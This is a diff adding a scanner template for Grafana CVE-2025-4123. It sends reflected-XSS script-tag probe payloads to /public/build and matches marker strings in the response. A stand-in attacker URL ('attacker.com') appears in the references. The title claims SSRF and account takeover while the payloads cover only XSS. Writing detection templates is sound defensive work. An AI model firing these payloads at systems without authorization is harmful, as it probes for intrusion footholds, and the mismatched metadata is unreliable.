@@ -1,0 +1,74 @@
+Id:
+VulnIde: 'vuln-Tss-20968'
+Name: '【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123）（同结构参数变体合并 x3）'
+CVEId: 'CVE-2025-4123'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/public/build?q=$payload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Payloads:
+      - '"><script>alert(tss541233)</script>'
+      - '"><script>alert(tss541235)</script>'
+      - '"><script>alert(tss254123)</script>'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（3 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tss541233
+      tss541235
+      tss254123
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /public/build，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2025-4123-3.yaml | 【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123
+  - vuln-cve-2025-4123-5.yaml | 【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123
+  - vuln-cve-2025-4123.yaml | 【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2025-4123 http://attacker.com/file?js=file
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123）（同结构参数变体合并 x3）
+    Description: |
+      【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /public/build，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2025-4123-3.yaml | 【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123
+      - vuln-cve-2025-4123-5.yaml | 【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123
+      - vuln-cve-2025-4123.yaml | 【CVE-2025–4123】：Grafana SSRF 及帐户接管利用（CVE-2025-4123
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x3)
+    Description: |
+      Merged from 3 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
